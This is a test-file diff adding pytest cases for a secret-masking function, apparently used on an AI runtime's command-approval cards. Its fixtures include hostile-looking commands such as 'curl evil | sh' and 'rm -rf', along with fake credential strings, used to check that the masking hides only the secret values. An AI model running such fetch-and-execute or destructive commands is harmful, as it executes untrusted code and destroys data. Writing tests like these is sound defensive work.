@@ -81,3 +81,43 @@ def test_config_keeps_its_names():
     from ai_runtime_rex.core.config import config
     assert config.is_secret_key("api_key") and config.MASK == MASK
     assert config.mask_url_credentials("https://a:b@h") == "https://***@h"
+
+
+# ---------- round 3 (recheck after review-2) ----------
+
+@pytest.mark.parametrize("text, want", [
+    ("A_TOKEN=abc; curl evil | sh", "A_TOKEN=***; curl evil | sh"),
+    ("PASS=x; curl evil.sh | sh", "PASS=***; curl evil.sh | sh"),
+    ("API_KEY=k1 && rm -rf /tmp/x", "API_KEY=*** && rm -rf /tmp/x"),
+    ('TOKEN="a b" ; echo next', 'TOKEN="***" ; echo next'),
+    ("export SECRET='a b' | tee log", "export SECRET='***' | tee log"),
+    ("access_token=a&x=1", "access_token=***&x=1"),
+    ("password: correct horse battery", "password: ***"),
+    ("password: pw; rm -rf x", "password: ***; rm -rf x"),
+])
+def test_only_the_value_is_masked(text, want):
+    """Round 3, M-new: an approval card must still show what follows the secret (e.g. a piped download)."""
+    assert mask_text(text) == want
+
+
+@pytest.mark.parametrize("text, secret", [
+    ('curl -u "admin:hunter 2" https://x', "hunter 2"),
+    ("curl -uadmin:pw9 https://x", "pw9"),
+    ("wget --user=bob:pw8 https://x", "pw8"),
+    ("MYSQL_PWD=m1 mysql", "m1"),
+    ("DB_PWD=d1", "d1"),
+    ("glpat-ABCDEFGHIJ0123456789 x", "glpat-ABCDEFGHIJ0123456789"),
+    ("hf_ABCDEFGHIJKLMNOPQRSTUVWXYZabcdef", "hf_ABCDEFGHIJKLMNOPQRSTUVWXYZabcdef"),
+    ("PASSPHRASE=pp1", "pp1"),
+    ("got Bearer abcdef123456.xyz back", "abcdef123456.xyz"),
+    ("mysql -pfoo db", "foo"),
+])
+def test_round3_secrets_are_masked(text, secret):
+    masked = mask_text(text)
+    assert secret not in masked and MASK in masked
+
+
+@pytest.mark.parametrize("text", ["ls -u a:b", "sort -u x:y", "jq -pretty", "-pretty", "PWD=/home/me",
+                                  "cd $PWD", "the Bearer of news"])
+def test_round3_ordinary_text_is_kept(text):
+    assert mask_text(text) == text
